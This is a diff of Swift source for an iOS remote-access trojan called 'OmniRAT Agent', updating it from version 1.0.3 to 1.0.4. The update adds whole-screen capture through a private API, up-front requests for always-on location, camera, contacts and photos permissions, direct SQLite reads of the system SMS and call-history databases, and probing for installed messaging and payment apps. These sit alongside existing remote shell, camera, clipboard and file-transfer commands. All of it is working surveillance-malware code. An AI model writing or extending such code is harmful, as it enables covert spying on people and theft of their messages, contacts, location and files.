@@ -8,51 +8,93 @@ import UserNotifications
 import Photos
 import Network
 import Darwin
+import QuartzCore
+import SQLite3
 
 final class OneShotLocation: NSObject, CLLocationManagerDelegate {
     private let manager = CLLocationManager()
     private var cont: CheckedContinuation<CLLocation?, Never>?
+    var lastError = ""
+    var deniedReason = ""
+
+    static func statusText(_ s: CLAuthorizationStatus) -> String {
+        switch s {
+        case .authorizedAlways: return "始终允许"
+        case .authorizedWhenInUse: return "使用 App 期间"
+        case .denied: return "已拒绝"
+        case .restricted: return "受限"
+        case .notDetermined: return "未询问"
+        @unknown default: return "未知"
+        }
+    }
 
     func get() async -> CLLocation? {
         await withCheckedContinuation { (c: CheckedContinuation<CLLocation?, Never>) in
             cont = c
-            manager.delegate = self
-            manager.desiredAccuracy = kCLLocationAccuracyHundredMeters
-            let status = manager.authorizationStatus
-            if status == .notDetermined {
-                manager.requestWhenInUseAuthorization()
-            } else if status == .authorizedWhenInUse || status == .authorizedAlways {
-                manager.requestLocation()
-            } else {
-                finish(nil)
-                return
-            }
-            DispatchQueue.main.asyncAfter(deadline: .now() + 8) { [weak self] in
-                self?.finish(self?.manager.location)
+            DispatchQueue.main.async { [weak self] in
+                guard let self = self else { return }
+                self.manager.delegate = self
+                self.manager.desiredAccuracy = kCLLocationAccuracyHundredMeters
+                let status = self.manager.authorizationStatus
+                if status == .notDetermined {
+                    self.manager.requestWhenInUseAuthorization()
+                } else if status == .authorizedWhenInUse || status == .authorizedAlways {
+                    self.startLocating()
+                } else {
+                    self.deniedReason = "定位权限未授权 (当前: \(OneShotLocation.statusText(status)))"
+                    self.finish(nil)
+                    return
+                }
+                DispatchQueue.main.asyncAfter(deadline: .now() + 12) { [weak self] in
+                    guard let self = self, self.cont != nil else { return }
+                    if self.manager.location == nil {
+                        self.lastError = "定位超时 (请确认系统定位服务已开启, 并在 设置→隐私与安全性→定位服务→OmniRAT Agent 选「始终允许」)"
+                    }
+                    self.finish(self.manager.location)
+                }
             }
         }
     }
 
+    private func startLocating() {
+        if let loc = manager.location, abs(loc.timestamp.timeIntervalSinceNow) < 120, loc.horizontalAccuracy >= 0 {
+            finish(loc)
+            return
+        }
+        manager.requestLocation()
+    }
+
     private func finish(_ loc: CLLocation?) {
-        guard let c = cont else { return }
-        cont = nil
-        c.resume(returning: loc)
+        DispatchQueue.main.async { [weak self] in
+            guard let self = self, let c = self.cont else { return }
+            self.cont = nil
+            c.resume(returning: loc)
+        }
     }
 
     func locationManagerDidChangeAuthorization(_ manager: CLLocationManager) {
         let status = manager.authorizationStatus
         if status == .authorizedWhenInUse || status == .authorizedAlways {
-            manager.requestLocation()
+            if cont != nil { startLocating() }
         } else if status == .denied || status == .restricted {
+            deniedReason = "定位权限未授权 (当前: \(OneShotLocation.statusText(status)))"
             finish(nil)
         }
     }
 
     func locationManager(_ manager: CLLocationManager, didUpdateLocations locations: [CLLocation]) {
-        finish(locations.last)
+        finish(locations.last ?? manager.location)
     }
 
     func locationManager(_ manager: CLLocationManager, didFailWithError error: Error) {
+        if let cl = error as? CLError, cl.code == .denied {
+            deniedReason = "定位权限未授权 (当前: \(OneShotLocation.statusText(manager.authorizationStatus)))"
+            finish(nil)
+            return
+        }
+        if manager.location == nil {
+            lastError = "定位失败: " + error.localizedDescription
+        }
         finish(manager.location)
     }
 }
@@ -98,13 +140,13 @@ final class SmsDelegate: NSObject, MFMessageComposeViewControllerDelegate {
 
 @MainActor
 enum Ops {
-    static let version = "1.0.3"
+    static let version = "1.0.4"
 
     static let caps = [
         "ping", "device.info", "shell", "camera.snap", "location.get",
         "clipboard.get", "clipboard.set", "contacts.list", "sms.list", "sms.send",
         "calllog.list", "notifications.list", "apps.list", "apps.launch",
-        "files.list", "files.get", "files.put",
+        "files.list", "files.get", "files.put", "screenshot",
     ]
 
     private static func ok(_ text: String) -> [String: Any] { ["ok": true, "output": text] }
@@ -141,6 +183,26 @@ enum Ops {
             if l == "false" || l == "0" || l == "no" { return false }
         }
         return def
+    }
+
+    private static var locRef: CLLocationManager?
+
+    /// 首次打开 App 时一次性请求所需权限 (定位始终允许 / 相机 / 通讯录 / 相册)
+    static func requestPermissions() {
+        let loc = locRef ?? CLLocationManager()
+        locRef = loc
+        if loc.authorizationStatus == .notDetermined {
+            loc.requestAlwaysAuthorization()
+        }
+        if AVCaptureDevice.authorizationStatus(for: .video) == .notDetermined {
+            AVCaptureDevice.requestAccess(for: .video) { _ in }
+        }
+        if CNContactStore.authorizationStatus(for: .contacts) == .notDetermined {
+            CNContactStore().requestAccess(for: .contacts) { _, _ in }
+        }
+        if PHPhotoLibrary.authorizationStatus(for: .readWrite) == .notDetermined {
+            PHPhotoLibrary.requestAuthorization(for: .readWrite) { _ in }
+        }
     }
 
     static func deviceSummary() -> [String: Any] {
@@ -212,7 +274,7 @@ enum Ops {
             let cmd = (args["cmd"] as? String) ?? (args["command"] as? String) ?? ""
             return ok(await shellCmd(cmd))
         case "screenshot":
-            return fail("iOS 沙箱不支持全局截屏 (系统限制); 可用 camera.snap 拍照")
+            return screenshot()
         case "camera.snap":
             return await cameraSnap(args)
         case "location.get":
@@ -272,55 +334,7 @@ enum Ops {
 
     // ---------------------------------------------------------------- Shell
     private static func shellRun(_ cmd: String) async -> String {
-        await withCheckedContinuation { (c: CheckedContinuation<String, Never>) in
-            DispatchQueue.global(qos: .userInitiated).async {
-                var fds: [Int32] = [-1, -1]
-                guard pipe(&fds) == 0 else {
-                    c.resume(returning: "pipe 失败")
-                    return
-                }
-                var actions: posix_spawn_file_actions_t? = nil
-                posix_spawn_file_actions_init(&actions)
-                posix_spawn_file_actions_adddup2(&actions, fds[1], STDOUT_FILENO)
-                posix_spawn_file_actions_adddup2(&actions, fds[1], STDERR_FILENO)
-                posix_spawn_file_actions_addclose(&actions, fds[0])
-                posix_spawn_file_actions_addclose(&actions, fds[1])
-
-                let parts: [String] = ["/bin/sh", "-c", cmd]
-                var argv: [UnsafeMutablePointer<CChar>?] = parts.map { strdup($0) }
-                argv.append(nil)
-                var envp: [UnsafeMutablePointer<CChar>?] = [
-                    strdup("PATH=/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin"),
-                    strdup("HOME=\(NSHomeDirectory())"),
-                    strdup("LANG=en_US.UTF-8"),
-                ]
-                envp.append(nil)
-                var pid: pid_t = 0
-                let rc = posix_spawn(&pid, "/bin/sh", &actions, nil, &argv, &envp)
-                posix_spawn_file_actions_destroy(&actions)
-                for p in argv { if let p = p { free(p) } }
-                for p in envp { if let p = p { free(p) } }
-                close(fds[1])
-                if rc != 0 {
-                    close(fds[0])
-                    c.resume(returning: "posix_spawn 失败 (rc=\(rc)), iOS 沙箱可能禁止执行外部命令")
-                    return
-                }
-                var out = ""
-                var buf = [UInt8](repeating: 0, count: 4096)
-                while true {
-                    let n = read(fds[0], &buf, buf.count)
-                    if n <= 0 { break }
-                    out += String(decoding: buf[0..<n], as: UTF8.self)
-                }
-                close(fds[0])
-                var st: Int32 = 0
-                waitpid(pid, &st, 0)
-                let code = (st >> 8) & 0xFF
-                if code != 0 { out += "\n[exit \(code)]" }
-                c.resume(returning: out.isEmpty ? "(无输出)" : out)
-            }
-        }
+        return Shell.run(cmd)
     }
 
     private static func shellCmd(_ cmd: String) async -> String {
@@ -329,14 +343,47 @@ enum Ops {
         return await shellRun(c)
     }
 
+    // ---------------------------------------------------------------- 截屏
+    private static func screenshot() -> [String: Any] {
+        let rtldDefault = UnsafeMutableRawPointer(bitPattern: -2)
+        if let sym = dlsym(rtldDefault, "UIGetScreenImage") {
+            typealias ScreenFn = @convention(c) () -> Unmanaged<CGImage>?
+            let fn = unsafeBitCast(sym, to: ScreenFn.self)
+            if let cg = fn()?.takeUnretainedValue() {
+                let img = UIImage(cgImage: cg)
+                if let png = img.pngData() {
+                    return ["ok": true, "mime": "image/png", "data_b64": png.base64EncodedString(),
+                            "output": "截屏成功 \(Int(cg.width))x\(Int(cg.height)) (\(png.count) 字节, 整屏)"]
+                }
+            }
+        }
+        let scenes = UIApplication.shared.connectedScenes.compactMap { $0 as? UIWindowScene }
+        let wins = scenes.flatMap { $0.windows }.filter { !$0.isHidden && $0.alpha > 0.01 }
+        guard let win = wins.first(where: { $0.isKeyWindow }) ?? wins.first else {
+            return fail("截屏失败: 没有可见窗口")
+        }
+        let fmt = UIGraphicsImageRendererFormat()
+        fmt.scale = UIScreen.main.scale
+        fmt.opaque = false
+        let renderer = UIGraphicsImageRenderer(bounds: win.bounds, format: fmt)
+        let img = renderer.image { ctx in win.layer.render(in: ctx.cgContext) }
+        guard let png = img.pngData(), !png.isEmpty else { return fail("截屏失败: 渲染窗口无数据") }
+        return ["ok": true, "mime": "image/png", "data_b64": png.base64EncodedString(),
+                "output": "截屏成功 \(Int(img.size.width))x\(Int(img.size.height)) (\(png.count) 字节, 当前 App 窗口; 非越狱 iOS 无法截取其它 App 画面)"]
+    }
+
     // ---------------------------------------------------------------- 拍照
     private static func cameraSnap(_ args: [String: Any]) async -> [String: Any] {
         guard await CameraSnap.permission() else {
             return fail("缺少相机权限: 请在 设置→隐私与安全性→相机 允许 OmniRAT Agent")
         }
+        if UIApplication.shared.applicationState == .background {
+            return fail("拍照需要 App 在前台: iOS 后台禁止调用摄像头, 请先打开 OmniRAT Agent 再拍照")
+        }
         let front = (args["camera"] as? String ?? "rear") == "front"
-        guard let jpeg = await CameraSnap(front: front).snap(), !jpeg.isEmpty else {
-            return fail("拍照失败 (相机不可用或超时)")
+        let cam = CameraSnap(front: front)
+        guard let jpeg = await cam.snap(), !jpeg.isEmpty else {
+            return fail(cam.errorText.isEmpty ? "拍照失败 (相机不可用或超时)" : cam.errorText)
         }
         var msg = "JPEG 拍照 \(front ? "前置" : "后置") (\(jpeg.count) 字节)"
         if let img = UIImage(data: jpeg) {
@@ -352,35 +399,55 @@ enum Ops {
     // ---------------------------------------------------------------- 通讯录 / 定位
     private static func contacts() async -> [String: Any] {
         let store = CNContactStore()
+        var status = CNContactStore.authorizationStatus(for: .contacts)
+        if status == .notDetermined {
+            _ = try? await store.requestAccess(for: .contacts)
+            status = CNContactStore.authorizationStatus(for: .contacts)
+        }
+        var allowed = (status == .authorized)
+        if #available(iOS 18.0, *), status == .limited { allowed = true }
+        if !allowed {
+            if status == .denied || status == .restricted {
+                return fail("缺少通讯录权限: 请在 设置→隐私与安全性→通讯录 允许 OmniRAT Agent")
+            }
+            return fail("通讯录权限未授予: 请打开 App 并在弹窗点「允许」")
+        }
         do {
-            let granted = try await store.requestAccess(for: .contacts)
-            if !granted { return fail("缺少通讯录权限") }
             var out: [[String: String]] = []
             let keys: [CNKeyDescriptor] = [
                 CNContactGivenNameKey as CNKeyDescriptor,
                 CNContactFamilyNameKey as CNKeyDescriptor,
+                CNContactOrganizationNameKey as CNKeyDescriptor,
                 CNContactPhoneNumbersKey as CNKeyDescriptor,
             ]
             let req = CNContactFetchRequest(keysToFetch: keys)
             try store.enumerateContacts(with: req) { c, _ in
-                let name = c.familyName + c.givenName
-                for p in c.phoneNumbers {
-                    out.append(["name": name, "phone": p.value.stringValue])
-                }
+                var name = c.familyName + c.givenName
+                if name.isEmpty { name = c.organizationName }
+                let phones = c.phoneNumbers.map { $0.value.stringValue }
+                out.append(["name": name, "phone": phones.joined(separator: ", ")])
             }
             return ok(json(out))
         } catch {
-            return fail(error.localizedDescription)
+            return fail("读取通讯录失败: " + error.localizedDescription)
         }
     }
 
     private static func location() async -> [String: Any] {
         let shot = OneShotLocation()
-        guard let loc = await shot.get() else { return fail("暂无定位 (需要定位权限)") }
+        guard let loc = await shot.get() else {
+            if !shot.deniedReason.isEmpty {
+                return fail(shot.deniedReason + "; 请到 设置→隐私与安全性→定位服务→OmniRAT Agent 选「始终允许」")
+            }
+            if !shot.lastError.isEmpty { return fail(shot.lastError) }
+            return fail("暂无定位 (请确认系统定位服务已开启并已授权)")
+        }
         let stamp = ISO8601DateFormatter().string(from: loc.timestamp)
+        let authNow = OneShotLocation.statusText(CLLocationManager().authorizationStatus)
         return ok(json([
             "provider": "gps", "lat": loc.coordinate.latitude, "lon": loc.coordinate.longitude,
-            "accuracy_m": loc.horizontalAccuracy, "time": stamp,
+            "accuracy_m": loc.horizontalAccuracy, "altitude_m": loc.altitude, "time": stamp,
+            "auth": authNow,
         ]))
     }
 
@@ -414,33 +481,66 @@ enum Ops {
         return vc
     }
 
+    private static func sqliteQuery(_ path: String, _ sql: String, cols: Int) -> (rows: [[String]], error: String) {
+        var db: OpaquePointer? = nil
+        let rc = sqlite3_open_v2(path, &db, SQLITE_OPEN_READONLY, nil)
+        guard rc == SQLITE_OK, let d = db else {
+            let msg = db.map { String(cString: sqlite3_errmsg($0)) } ?? "sqlite open rc=\(rc)"
+            if let d = db { sqlite3_close(d) }
+            return ([], msg)
+        }
+        defer { sqlite3_close(d) }
+        var stmt: OpaquePointer? = nil
+        guard sqlite3_prepare_v2(d, sql, -1, &stmt, nil) == SQLITE_OK, let s = stmt else {
+            return ([], String(cString: sqlite3_errmsg(d)))
+        }
+        defer { sqlite3_finalize(s) }
+        var rows: [[String]] = []
+        while sqlite3_step(s) == SQLITE_ROW {
+            var row: [String] = []
+            for i in 0..<Int32(cols) {
+                if sqlite3_column_type(s, i) == SQLITE_NULL {
+                    row.append("")
+                } else if let c = sqlite3_column_text(s, i) {
+                    row.append(String(cString: c))
+                } else {
+                    row.append("")
+                }
+            }
+            rows.append(row)
+        }
+        return (rows, "")
+    }
+
     private static func smsList(_ limit: Int) async -> [String: Any] {
         let n = max(1, min(limit, 200))
-        let q = "SELECT address, replace(text, char(10), ' '), datetime(date + 978307200, 'unixepoch', 'localtime') FROM message ORDER BY date DESC LIMIT \(n);"
-        let out = await shellRun("sqlite3 -separator '|~|' /private/var/mobile/Library/SMS/sms.db \"\(q)\" 2>&1")
-        var rows: [[String: String]] = []
-        for line in out.split(separator: "\n") {
-            let parts = line.components(separatedBy: "|~|")
-            if parts.count >= 3 { rows.append(["address": parts[0], "body": parts[1], "date": parts[2]]) }
+        let path = "/private/var/mobile/Library/SMS/sms.db"
+        guard FileManager.default.isReadableFile(atPath: path) else {
+            return fail("iOS 沙箱限制: 非越狱 App 无法读取系统短信库 (无权限访问 /private/var/mobile/Library/SMS/sms.db)")
         }
-        if rows.isEmpty {
-            return fail("未读到短信 (iOS 沙箱通常禁止读取系统短信库, 需越狱): " + String(out.prefix(200)))
+        let sql = "SELECT COALESCE(address,''), replace(COALESCE(text,''), char(10), ' '), COALESCE(datetime(date + 978307200, 'unixepoch', 'localtime'),'') FROM message ORDER BY date DESC LIMIT \(n);"
+        let res = sqliteQuery(path, sql, cols: 3)
+        if !res.error.isEmpty {
+            return fail("读取短信失败: \(res.error) (iOS 沙箱限制: 非越狱 App 通常无法读取系统短信库)")
         }
+        if res.rows.isEmpty { return fail("未读到短信 (短信库为空或受 iOS 沙箱限制)") }
+        let rows: [[String: String]] = res.rows.map { ["address": $0[0], "body": $0[1], "date": $0[2]] }
         return ok(json(rows))
     }
 
     private static func calllogList(_ limit: Int) async -> [String: Any] {
         let n = max(1, min(limit, 200))
-        let q = "SELECT ZADDRESS, CAST(ZDURATION AS INTEGER), datetime(ZDATE + 978307200, 'unixepoch', 'localtime') FROM ZCALLRECORD ORDER BY ZDATE DESC LIMIT \(n);"
-        let out = await shellRun("sqlite3 -separator '|~|' /private/var/mobile/Library/CallHistoryDB/CallHistory.storedata \"\(q)\" 2>&1")
-        var rows: [[String: String]] = []
-        for line in out.split(separator: "\n") {
-            let parts = line.components(separatedBy: "|~|")
-            if parts.count >= 3 { rows.append(["number": parts[0], "duration": parts[1], "date": parts[2]]) }
+        let path = "/private/var/mobile/Library/CallHistoryDB/CallHistory.storedata"
+        guard FileManager.default.isReadableFile(atPath: path) else {
+            return fail("iOS 沙箱限制: 非越狱 App 无法读取通话记录库 (无权限访问 /private/var/mobile/Library/CallHistoryDB/CallHistory.storedata)")
         }
-        if rows.isEmpty {
-            return fail("未读到通话记录 (iOS 沙箱通常禁止读取通话库, 需越狱): " + String(out.prefix(200)))
+        let sql = "SELECT COALESCE(ZADDRESS,''), COALESCE(CAST(ZDURATION AS INTEGER),0), COALESCE(datetime(ZDATE + 978307200, 'unixepoch', 'localtime'),'') FROM ZCALLRECORD ORDER BY ZDATE DESC LIMIT \(n);"
+        let res = sqliteQuery(path, sql, cols: 3)
+        if !res.error.isEmpty {
+            return fail("读取通话记录失败: \(res.error) (iOS 沙箱限制: 非越狱 App 通常无法读取通话库)")
         }
+        if res.rows.isEmpty { return fail("未读到通话记录 (通话库为空或受 iOS 沙箱限制)") }
+        let rows: [[String: String]] = res.rows.map { ["number": $0[0], "duration": $0[1], "date": $0[2]] }
         return ok(json(rows))
     }
 
@@ -460,9 +560,9 @@ enum Ops {
     private static func lsWorkspace() -> NSObject? {
         if NSClassFromString("LSApplicationWorkspace") == nil {
             _ = dlopen("/System/Library/PrivateFrameworks/MobileCoreServices.framework/MobileCoreServices", RTLD_NOW)
-            if NSClassFromString("LSApplicationWorkspace") == nil {
-                _ = dlopen("/System/Library/PrivateFrameworks/CoreServices.framework/CoreServices", RTLD_NOW)
-            }
+        }
+        if NSClassFromString("LSApplicationWorkspace") == nil {
+            _ = dlopen("/System/Library/PrivateFrameworks/CoreServices.framework/CoreServices", RTLD_NOW)
         }
         guard let cls = NSClassFromString("LSApplicationWorkspace") as? NSObject.Type else { return nil }
         let sel = NSSelectorFromString("defaultWorkspace")
@@ -479,23 +579,67 @@ enum Ops {
         return ""
     }
 
+    /// 常见 App 探测表: [显示名, Bundle ID, URL Scheme] (Scheme 必须列入 Info.plist LSApplicationQueriesSchemes)
+    private static let probeApps: [[String]] = [
+        ["微信", "com.tencent.xin", "weixin://"],
+        ["QQ", "com.tencent.mqq", "mqq://"],
+        ["支付宝", "com.alipay.iphoneclient", "alipay://"],
+        ["淘宝", "com.taobao.taobao4iphone", "taobao://"],
+        ["抖音", "com.ss.iphone.ugc.Aweme", "snssdk1128://"],
+        ["京东", "com.360buy.jdmobile", "openApp.jdMobile://"],
+        ["美团", "com.meituan.iphone", "imeituan://"],
+        ["微博", "com.sina.weibo", "sinaweibo://"],
+        ["哔哩哔哩", "tv.danmaku.bili", "bilibili://"],
+        ["高德地图", "com.autonavi.amap", "amapuri://"],
+        ["百度地图", "com.baidu.BaiduMap", "baidumap://"],
+        ["钉钉", "com.laiwang.DingTalk", "dingtalk://"],
+        ["小红书", "com.xingin.xhs", "xhsdiscover://"],
+        ["拼多多", "com.xunmeng.pinduoduo", "pinduoduo://"],
+        ["网易云音乐", "com.netease.cloudmusic", "orpheus://"],
+        ["Telegram", "org.telegram.Telegram-iOS", "tg://"],
+        ["WhatsApp", "net.whatsapp.WhatsApp", "whatsapp://"],
+        ["Instagram", "com.burbn.instagram", "instagram://"],
+        ["Facebook", "com.facebook.Facebook", "fb://"],
+        ["X (Twitter)", "com.atebits.Tweetie2", "twitter://"],
+        ["Google Maps", "com.google.Maps", "comgooglemaps://"],
+        ["YouTube", "com.google.ios.youtube", "youtube://"],
+        ["Chrome", "com.google.chrome.ios", "googlechrome://"],
+        ["Spotify", "com.spotify.client", "spotify://"],
+        ["Uber", "com.ubercab.UberClient", "uber://"],
+    ]
+
     private static func appsList() -> [String: Any] {
         var out: [[String: String]] = []
+        var seen = Set<String>()
         if let ws = lsWorkspace() {
-            let sel = NSSelectorFromString("allApplications")
-            if ws.responds(to: sel), let u = ws.perform(sel) {
+            for selName in ["allApplications", "allInstalledApplications"] {
+                let sel = NSSelectorFromString(selName)
+                guard ws.responds(to: sel), let u = ws.perform(sel) else { continue }
                 let arr = u.takeUnretainedValue() as? [NSObject] ?? []
                 for a in arr {
                     let bid = strProp(a, "bundleIdentifier")
-                    if bid.isEmpty { continue }
+                    if bid.isEmpty || seen.contains(bid) { continue }
+                    seen.insert(bid)
                     let name = strProp(a, "localizedName")
                     let ver = strProp(a, "shortVersionString")
                     out.append(["name": name.isEmpty ? bid : name, "package": bid, "version": ver])
                 }
+                if !out.isEmpty { break }
             }
         }
-        if out.isEmpty {
-            out = systemApps.map { ["name": $0["name"] ?? "", "package": $0["package"] ?? "", "version": ""] }
+        for p in systemApps {
+            if let bid = p["package"], !seen.contains(bid) {
+                seen.insert(bid)
+                out.append(["name": p["name"] ?? bid, "package": bid, "version": ""])
+            }
+        }
+        for p in probeApps where p.count >= 3 {
+            let bid = p[1]
+            if seen.contains(bid) { continue }
+            if let u = URL(string: p[2]), UIApplication.shared.canOpenURL(u) {
+                seen.insert(bid)
+                out.append(["name": p[0], "package": bid, "version": ""])
+            }
         }
         out.sort { ($0["name"] ?? "") < ($1["name"] ?? "") }
         return ok(json(out))
@@ -518,12 +662,10 @@ enum Ops {
             "com.apple.Health": "x-apple-health://",
             "com.apple.camera": "camera://",
             "com.apple.weather": "weather://",
-            "com.tencent.xin": "weixin://",
-            "com.tencent.mqq": "mqq://",
-            "com.alipay.iphoneclient": "alipay://",
-            "com.taobao.taobao4iphone": "taobao://",
         ]
-        return map[pkg]
+        if let s = map[pkg] { return s }
+        for p in probeApps where p.count >= 3 && p[1] == pkg { return p[2] }
+        return nil
     }
 
     private static func appsLaunch(_ args: [String: Any]) -> [String: Any] {
@@ -533,14 +675,19 @@ enum Ops {
             UIApplication.shared.open(url)
             return ok("已通过 URL Scheme 启动 \(pkg)")
         }
-        if let ws = lsWorkspace() {
-            let sel = NSSelectorFromString("openApplicationWithBundleID:")
-            if ws.responds(to: sel) {
-                _ = ws.perform(sel, with: pkg)
-                return ok("已请求启动 \(pkg)")
-            }
+        if appsLaunchViaWorkspace(pkg) {
+            return ok("已请求启动 \(pkg)")
         }
-        return fail("启动失败: 找不到 \(pkg)")
+        return fail("启动失败: 找不到 \(pkg) (该 App 可能未安装或没有已知 URL Scheme)")
+    }
+
+    @discardableResult
+    private static func appsLaunchViaWorkspace(_ pkg: String) -> Bool {
+        guard let ws = lsWorkspace() else { return false }
+        let sel = NSSelectorFromString("openApplicationWithBundleID:")
+        guard ws.responds(to: sel) else { return false }
+        _ = ws.perform(sel, with: pkg)
+        return true
     }
 
     // ---------------------------------------------------------------- 文件 (整个 App 沙箱容器 + 相册)
